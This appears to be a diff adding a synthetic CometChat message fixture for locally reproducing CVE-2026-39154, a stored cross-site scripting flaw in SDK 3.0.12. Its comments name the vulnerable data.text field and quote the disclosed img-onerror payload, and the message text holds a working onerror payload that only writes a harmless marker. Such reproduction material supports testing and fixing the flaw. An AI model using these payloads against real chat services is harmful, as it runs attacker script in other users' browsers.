@@ -1,0 +1,19 @@
+{
+  "_note": "SYNTHETIC stored-message object for the local CVE-2026-39154 reproduction. No live CometChat service is involved. This mirrors the shape of a CometChat TextMessage as it would be returned by the /v3.0/messages history for a group conversation.",
+  "_injection_point": "data.text  <-- attacker-controlled field. The SDK 3.0.12 render path inserts this string into the DOM without contextual output encoding, so HTML markup inside it is parsed and executed.",
+  "_original_writeup_payload": "<img src=x onerror=alert(document.domain)>",
+  "_note_on_this_marker": "The onerror action below is a HARMLESS local marker (it writes RESULT: XSS-FIRED into the page and sets a flag). The injection VECTOR (an <img> with a failing src firing onerror) is identical to the disclosed report.",
+
+  "id": "1001",
+  "muid": "synthetic-0001",
+  "conversationId": "group_demo-group",
+  "sender": { "uid": "attacker", "name": "attacker" },
+  "receiverType": "group",
+  "receiver": "demo-group",
+  "category": "message",
+  "type": "text",
+  "data": {
+    "text": "<img src=x onerror=\"window.__xss_fired=true;var r=document.getElementById('result');if(r){r.textContent='RESULT: XSS-FIRED';r.className='fired';}document.title='XSS-FIRED';console.log('XSS-FIRED via data.text onerror');\">"
+  },
+  "sentAt": 1770000000
+}
